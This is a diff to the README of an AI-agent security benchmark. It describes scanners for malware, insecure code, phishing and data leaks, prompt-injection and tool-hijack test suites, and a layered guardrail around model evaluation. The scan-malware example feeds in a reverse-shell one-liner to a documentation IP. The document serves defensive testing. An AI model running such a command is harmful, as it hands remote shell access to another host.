@@ -3,7 +3,7 @@
 [![CI](https://github.com/tu2090-ops/breachbench/actions/workflows/ci.yml/badge.svg)](https://github.com/tu2090-ops/breachbench/actions/workflows/ci.yml)
 [![Python 3.9+](https://img.shields.io/badge/python-3.9%2B-blue.svg)](pyproject.toml)
 
-BreachBench is a solo, open-source AI-agent security benchmark by Tanushree Umathe. It measures how well scanners, agents, and models handle malware and supply-chain lures, insecure code (OWASP / CWE), phishing and BEC, prompt injection, and OWASP API Top 10 flaws. A 3-layer Guardrail Shield (L1 input pre-screen, L2 spotlighting of untrusted input, L3 output enforcement) can wrap agent evaluation against Ollama or OpenAI-compatible models. The project ships a CLI, a FastAPI service, evaluation corpora, an OWASP lab API, and a scenario walker.
+BreachBench is a solo, open-source AI-agent security benchmark by Tanushree Umathe. It measures how well scanners, agents, and models handle malware and supply-chain lures, insecure code (OWASP / CWE), phishing and BEC, prompt injection, data leaks, and OWASP API Top 10 flaws. A 3-layer Guardrail Shield (L1 input pre-screen, L2 spotlighting of untrusted input / tool output / retrieved docs, L3 output DLP and enforcement) can wrap agent evaluation against Ollama or OpenAI-compatible models. The project ships a CLI, a FastAPI service, evaluation corpora, an OWASP lab API, and a scenario walker.
 
 ## Table of contents
 
@@ -83,12 +83,12 @@ Both commands execute `tests/test_breachbench.py`. CI runs them in that order.
 breachbench benchmark
 ```
 
-This runs the full deterministic suites (phishing, prompt-injection canary, OWASP API surface, code, malware, and the offline agent evaluator) and writes:
+This runs the full CPU suites (phishing, data-leak DLP, OWASP API surface including `/hardened/*` legit counterparts, code, malware, and agent arms `echo` / `echo+shield`) and writes a **Tripwire-style per-scan accuracy** report:
 
 - `results/latest_report.json`
 - `results/latest_report.md`
 
-No network model is required. Default flags are `--llm-backend heuristic` and output paths under `results/`.
+No network model is required. Default flags are `--llm-backend heuristic`, `--agent-arms echo,echo+shield`, and output paths under `results/`. `--provider deterministic` is a CI fixture, not a published result. Pass `--live-lab` to probe `labs/vulnerable_api` (skipped if it is not running) and `--stability-runs 2` for a two-run scanner stability check.
 
 ## Architecture
 
@@ -98,7 +98,7 @@ flowchart TD
   user --> api["FastAPI"]
   cli --> core["Engine / scanners / agent eval"]
   api --> core
-  core --> scanners["Code, malware, phishing scanners"]
+  core --> scanners["Code, malware, phishing, data-leak scanners"]
   core --> surface["OWASP API analyzer"]
   core --> walker["Scenario walker"]
   core --> agent["Agent eval"]
@@ -122,11 +122,11 @@ Passing `--shield` to `eval-agent`, or running `compare-shield`, enables `breach
 
 | Layer | Function | What it does |
 |---|---|---|
-| **L1** | `prescreen_input` | Scans the untrusted prompt and any embedded code, artifact, or email with `scan_code_snippet`, `scan_malware_payload`, `score_phishing_email`, plus regexes for malware-authoring requests and injection / tool-hijack markers. |
-| **L2** | `build_spotlighted_messages` | Wraps untrusted content in `<untrusted_input_data>` tags and injects pre-screen telemetry (CWEs, OWASP categories, malware indicators, injection warnings) into the system prompt. |
-| **L3** | `enforce_output_shield` | Redacts leaked canary tokens, blocks malware-authoring or unauthorized SSH deploy compliance, neutralizes forced `clear` / `SAFE` verdicts, and appends a `BreachBench Shield findings` section when the model omits detected issues. |
+| **L1** | `prescreen_input` | Scans the untrusted prompt plus tool output, retrieved docs, and email bodies with `scan_code_snippet`, `scan_malware_payload`, `score_phishing_email`, encoded-exfil / obfuscated jailbreak detectors, and regexes for malware-authoring requests and injection / tool-hijack markers. |
+| **L2** | `build_spotlighted_messages` | Wraps untrusted content in `<untrusted_input_data>`, `<untrusted_tool_output>`, `<untrusted_retrieved_doc>`, and `<untrusted_email_body>` tags and injects pre-screen telemetry into the system prompt. |
+| **L3** | `enforce_output_shield` | Redacts leaked canaries, synthetic secrets, and synthetic PII (including encoded forms), strips tool calls to unknown destinations, blocks malware-authoring or unauthorized SSH deploy compliance, neutralizes forced `clear` / `SAFE` verdicts, and appends a `BreachBench Shield findings` section when the model omits detected issues. |
 
-Per-task `shield_actions` in JSON reports can include `input_prescreen`, `prompt_spotlighting`, `output_canary_redacted`, `output_malware_request_blocked`, `output_tool_hijack_blocked`, `output_injection_neutralized`, and `output_findings_appended`.
+Per-task `shield_actions` in JSON reports can include `input_prescreen`, `prompt_spotlighting`, `output_canary_redacted`, `output_dlp_redacted`, `output_tool_call_blocked`, `output_malware_request_blocked`, `output_tool_hijack_blocked`, `output_injection_neutralized`, and `output_findings_appended`. Over-refusal on legit tasks is reported in the accuracy table, not only attack block rate.
 
 ### Shielded test-case flow
 
@@ -170,9 +170,28 @@ breachbench scan-code samples/code/safe_service.py
 breachbench scan-code samples/code/ --json
 ```
 
+### `scan-dataleak`
+
+Scan a candidate answer (and optional planted synthetic canaries) for data leaks, or evaluate the bundled corpus.
+
+```bash
+breachbench scan-dataleak --corpus --json
+breachbench scan-dataleak --answer "here is sk-bb-synth-CANARY-1111-DO-NOT-USE" \
+  --canary sk-bb-synth-CANARY-1111-DO-NOT-USE --json
+```
+
+### `scan-api`
+
+Score `data/api_eval.json` including each `/hardened/*` counterpart as a legit case. `--live-lab` sends requests to `labs/vulnerable_api` and is skipped if the lab is not running.
+
+```bash
+breachbench scan-api --json
+breachbench scan-api --live-lab --lab-url http://127.0.0.1:8002
+```
+
 ### `scan-malware`
 
-Scan a file, directory, or inline payload for reverse shells, obfuscated execution, credential exfiltration, supply-chain hooks, high-risk lure filenames, and Unicode stealth markers.
+Scan a file, directory, or inline payload for reverse shells, obfuscated execution, credential exfiltration, supply-chain hooks, cron persistence, high-risk lure filenames, and Unicode stealth markers.
 
 | Argument | Description |
 |---|---|
@@ -187,7 +206,7 @@ breachbench scan-malware "bash -i >& /dev/tcp/198.51.100.44/4444 0>&1"
 
 ### `eval-agent`
 
-Evaluate an agent on 15 tasks in three suites (5 each): `malware_refusal_and_detection`, `code_vulnerability_detection`, `prompt_injection_and_tool_hijack`. Exit code is `0` only when the overall pass rate is 100%.
+Evaluate an agent on 45 tasks in three suites (10 attack + 5 legit each): `malware_refusal_and_detection`, `code_vulnerability_detection`, `prompt_injection_and_tool_hijack`. Grading uses a structured `verdict` (`refuse` / `flag` / `allow`) plus optional CWEs, not substring matching of `"safe"` inside `"unsafe"`. Exit code is `0` only when the overall pass rate is 100%. `--provider deterministic` is a test fixture.
 
 | Flag | Default | Description |
 |---|---|---|
@@ -230,7 +249,7 @@ breachbench compare-shield \
 
 ### `benchmark`
 
-Full deterministic multi-domain run (no live LLM unless you change `--llm-backend`).
+Full CPU multi-domain run with a Tripwire-style per-scan accuracy table (no live LLM unless you change `--llm-backend` or add an ollama/openai arm).
 
 | Flag | Default | Description |
 |---|---|---|
@@ -238,6 +257,9 @@ Full deterministic multi-domain run (no live LLM unless you change `--llm-backen
 | `--md` | `results/latest_report.md` | Markdown report |
 | `--llm-backend` | `heuristic` | `heuristic`, `ollama`, or `hf` (phishing enrichment only) |
 | `--llm-model` | `qwen2.5-coder:7b` | Model id when the backend is not `heuristic` |
+| `--agent-arms` | `echo,echo+shield` | Comma list of `provider[+shield]` arms. `deterministic` is a fixture, not a published result. |
+| `--live-lab` | off | Probe `labs/vulnerable_api`; skipped if nothing is listening |
+| `--stability-runs` | `1` | Set to `2` for a two-run scanner stability check |
 
 ```bash
 breachbench benchmark --out results/latest_report.json --md results/latest_report.md
@@ -249,7 +271,7 @@ See [Multi-machine runner](#multi-machine-runner).
 
 ## FastAPI service
 
-Start the evaluation service (version `1.3.2` from `breachbench.__version__`):
+Start the evaluation service (version `1.4.0` from `breachbench.__version__`):
 
 ```bash
 uvicorn app.main:app --host 127.0.0.1 --port 8001
@@ -262,6 +284,8 @@ Interactive docs are at `http://127.0.0.1:8001/docs`.
 | `GET` | `/v1/health` | — | Status, version, and capability list |
 | `POST` | `/v1/code/scan` | `{"code": "...", "filename": "<snippet>"}` | Scan a code snippet |
 | `POST` | `/v1/malware/scan` | `{"content": "...", "filename": "<payload>"}` | Scan a payload |
+| `POST` | `/v1/dataleak/scan` | `answer`, optional `canaries`, `outbound_urls`, `tool_calls` | DLP / synthetic canary leak scan |
+| `GET` | `/v1/dataleak/eval` | — | Evaluate the bundled data-leak corpus |
 | `POST` | `/v1/agent/eval` | `provider`, `model`, optional `base_url`, `api_mode`, `suite`, `shield` | Run the agent eval suite |
 | `POST` | `/v1/phishing/score` | `subject`, `body`, optional sender fields, `llm_backend`, `llm_model` | Score an email |
 | `POST` | `/v1/surface/analyze` | optional `openapi_spec` or `endpoints` | OWASP API Top 10 analyzer; empty body uses `data/api_eval.json` |
@@ -336,44 +360,32 @@ If Ollama is not running, `eval-agent --provider ollama` raises: `Could not conn
 
 | Category | How to run | Corpus / sample | Size |
 |---|---|---|---|
-| Malware and supply-chain | `scan-malware`, `benchmark`, agent suite `malware_refusal_and_detection` | `data/malware_eval.json`, `samples/malware/` | 12 artifacts; 5 agent tasks |
-| Insecure code (OWASP / CWE) | `scan-code`, `benchmark`, agent suite `code_vulnerability_detection` | `data/code_eval.json`, `samples/code/` | 12 snippets; 5 agent tasks |
-| Prompt injection and tool hijack | `eval-agent --suite prompt_injection_and_tool_hijack`, phishing injection subset | `data/agent_eval_tasks.json`, 2 rows in `data/phishing_eval.jsonl` | 5 agent tasks; 2 canary cases |
-| Phishing, BEC, MFA-fatigue | `POST /v1/phishing/score`, `benchmark` | `data/phishing_eval.jsonl` | 30 emails |
-| OWASP API Top 10 | `POST /v1/surface/analyze`, `benchmark` | `data/api_eval.json` | 10 endpoints |
+| Malware and supply-chain | `scan-malware`, `benchmark`, agent suite `malware_refusal_and_detection` | `data/malware_eval.json`, `samples/malware/` | 16 attack / 12 legit; 10+5 agent tasks |
+| Insecure code (OWASP / CWE) | `scan-code`, `benchmark`, agent suite `code_vulnerability_detection` | `data/code_eval.json`, `samples/code/` | 16 attack / 12 legit; 10+5 agent tasks |
+| Prompt injection and tool hijack | `eval-agent --suite prompt_injection_and_tool_hijack`, phishing injection subset | `data/agent_eval_tasks.json`, phishing injection rows | 10+5 agent tasks |
+| Phishing, BEC, MFA-fatigue | `POST /v1/phishing/score`, `benchmark` | `data/phishing_eval.jsonl` | 24 attack / 18 legit |
+| Data leak / DLP | `scan-dataleak`, `benchmark` | `data/dataleak_eval.json` | 12 attack / 8 legit |
+| OWASP API Top 10 | `POST /v1/surface/analyze`, `scan-api`, `benchmark` | `data/api_eval.json` | 10 `/vuln/*` attack + 10 `/hardened/*` legit |
 | Multi-step scenarios | `GET /v1/scenarios`, `POST /v1/scenario/walk` | `data/scenarios_eval.json` | 5 scenarios (`SCEN-001` … `SCEN-005`) |
-| Agent eval (all suites) | `eval-agent`, `compare-shield` | `data/agent_eval_tasks.json` | 15 tasks |
+| Agent eval (all suites) | `eval-agent`, `compare-shield` | `data/agent_eval_tasks.json` | 45 tasks (30 attack / 15 legit) |
 
 Offline providers: `deterministic` is the CI reference defender; `echo` is a weak stub that complies with unsafe requests so you can measure shield lift without a GPU.
 
 ## How to read results
 
-CLI scanners print a human-readable table unless you pass `--json`. `eval-agent` prints per-suite pass rates and per-task `PASS` / `FAIL`. `compare-shield` prints unshielded vs shielded counts plus `shield_actions`.
+CLI scanners print a human-readable table unless you pass `--json`. `eval-agent` prints per-suite pass rates and per-task `PASS` / `FAIL`. `compare-shield` prints unshielded vs shielded counts, attack success, legit pass, and over-refusal. `breachbench benchmark` prints the per-scan accuracy table (Attacks, Legit, Caught/Missed, FP / over-refusal, Accuracy, Balanced accuracy, FPR, F1) plus "Where it still fails".
 
 JSON reports use these top-level fields (see checked-in snapshots):
 
 | File | What it contains |
 |---|---|
-| `results/latest_report.json` | Deterministic `benchmark` snapshot: phishing precision/recall/F1, injection resistance, API / code / malware metrics, agent pass rate, elapsed milliseconds |
-| `results/latest_report.md` | Markdown summary of the same run |
+| `results/latest_report.json` | `benchmark` snapshot: per-scan accuracy object, API hardened counts, data-leak metrics, fixture-only deterministic agent field, elapsed milliseconds |
+| `results/latest_report.md` | Tripwire-style accuracy table for the same run |
 | `results/compare_shield.json` | Side-by-side `eval-agent` for `ollama` / `qwen2.5-coder:1.5b` with and without `--shield` |
 | `results/compare_shield.md` | Markdown table of that comparison |
 | `results/ollama_qwen2.5_coder_1.5b_eval.json` | Unshielded `eval-agent` run for the same Ollama model |
 
-Checked-in snapshot figures (do not treat them as a live SLA; re-run to reproduce):
-
-**`results/latest_report.json`** (`llm_backend`: `heuristic`, generated `2026-10-27`):
-
-| Suite | Samples / tasks | Precision | Recall | F1 / pass rate | False positive rate |
-|---|---:|---:|---:|---:|---:|
-| Phishing, BEC and MFA-fatigue triage | 30 | 100.00% | 100.00% | 100.00% | 0.00% |
-| Prompt injection and canary guard | 2 | — | 100.00% resistance | 2/2 neutralized, 0 canary leaks | — |
-| OWASP API Security Top 10 surface | 10 | 100.00% | 100.00% | — | 0 hardened false positives |
-| Static code vulnerability scanner | 12 | 100.00% | 100.00% | 100.00% | 0.00% |
-| Malware and supply-chain detector | 12 | 100.00% | 100.00% | 100.00% | 0.00% |
-| AI agent security evaluation | 15 | — | — | 15/15 (100.00%) | — |
-
-The same JSON also records phishing `subtype_accuracy` 0.6333 and `top10_cause_accuracy` 0.8333.
+Checked-in snapshot figures (do not treat them as a live SLA; re-run `breachbench benchmark` to reproduce). The default report is the per-scan accuracy table; older precision/recall snapshots in `results/` may lag the live corpora.
 
 **`results/compare_shield.json`** (`ollama`, `qwen2.5-coder:1.5b`, generated `2026-10-28`):
 
@@ -396,6 +408,9 @@ breachbench/
 │   ├── engine.py               # Phishing, API analyzer, scenario walker
 │   ├── code_scanner.py
 │   ├── malware_scanner.py
+│   ├── dataleak.py             # Synthetic canary / DLP scanner
+│   ├── accuracy.py             # Tripwire-style per-scan accuracy
+│   ├── lab_probe.py            # Optional live OWASP lab probes
 │   ├── agent_eval.py
 │   ├── shield.py               # L1 / L2 / L3 Guardrail Shield
 │   └── multi_machine.py        # Permission-gated SSH runner
@@ -406,8 +421,9 @@ breachbench/
 ├── samples/malware/
 ├── results/                    # Checked-in JSON / Markdown snapshots
 ├── tests/test_breachbench.py
+├── tests/test_hardening.py     # Data-leak, DLP, grading, accuracy, API hardened scoring
 ├── install.sh                  # Local or multi-machine installer with permission gate
-├── pyproject.toml              # Package metadata, version 1.3.2
+├── pyproject.toml              # Package metadata, version 1.4.0
 ├── CONTRIBUTING.md
 ├── ETHICS.md
 ├── SECURITY.md
@@ -435,7 +451,7 @@ Every `/vuln/*` path in `data/api_eval.json` is implemented, including `/hardene
 
 ## Multi-machine runner
 
-`breachbench deploy-machines` never SSHes until you pass `--confirm-permission` (or type `YES_I_HAVE_AUTHORIZATION` at an interactive prompt) **and** the host has `"authorized": true` in the allowlist. Default allowlist: `config/machines.example.json`. Every attempt is appended to `results/deployment_audit.jsonl` (gitignored).
+`breachbench deploy-machines` never SSHes until you pass `--confirm-permission` (or type `YES_I_HAVE_AUTHORIZATION` at an interactive prompt) **and** the host has `"authorized": true` in the allowlist. Default allowlist: `config/machines.json` if you created one, otherwise `config/machines.example.json` (gitignored local file; the example ships with `"authorized": true` only for `127.0.0.1`). Every attempt is appended to `results/deployment_audit.jsonl` (gitignored).
 
 | Flag | Description |
 |---|---|
@@ -455,7 +471,7 @@ breachbench deploy-machines \
   --no-interactive
 ```
 
-Copy the example file, set `"authorized": true` only on hosts you own or have written permission to test, then add `--execute` if you intend to run over SSH. See [ETHICS.md](ETHICS.md).
+Copy `config/machines.example.json` to `config/machines.json` and set `"authorized": true` only on hosts you own or have written permission to test, then add `--execute` if you intend to run over SSH. Do not commit `machines.json`. See [ETHICS.md](ETHICS.md).
 
 `./install.sh --local --confirm-permission` runs `python3 -m pip install -e .` on this machine. Dry-run both modes without changing hosts:
 
